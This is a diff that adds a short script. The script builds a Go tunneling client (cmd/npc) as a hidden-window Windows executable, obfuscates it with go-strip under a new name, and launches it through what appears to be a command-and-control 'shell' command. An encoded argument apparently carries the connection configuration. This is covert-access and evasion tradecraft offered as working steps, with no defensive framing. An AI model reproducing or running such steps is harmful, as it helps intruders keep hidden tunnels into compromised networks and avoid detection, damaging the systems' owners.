@@ -1,0 +1,8 @@
+
+
+set GOOS=windows
+go build -o cmd/npc/ppc.exe -ldflags "-w -s -H=windowsgui" --trimpath cmd/npc/npc.go
+
+go-strip.exe -a -f ppc.exe -output ppx.exe
+
+shell ppc.exe -x=+VmkSb4quk4OHT6+CS/472fmfzoNQJTjkusN30KPBWIsF3nYAW03sVCMghQIhhu63YWVX+0OkZ93ii3aV41Mtg==
